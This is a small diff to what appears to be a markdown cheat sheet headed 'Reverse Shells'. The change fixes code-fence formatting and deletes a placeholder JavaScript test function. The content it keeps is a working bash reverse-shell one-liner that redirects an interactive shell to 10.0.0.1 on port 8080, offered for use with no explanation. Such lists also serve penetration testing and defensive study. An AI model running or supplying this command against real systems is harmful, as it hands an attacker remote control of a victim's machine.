@@ -1,13 +1,7 @@
 __Reverse Shells__
 * bash
-''' 
+``` 
 bash -i >& /dev/tcp/10.0.0.1/8080 0>&1 
-'''
-
-```
-function test() {
-  console.log("notice the blank line before this function?");
-}
 ```
 
 
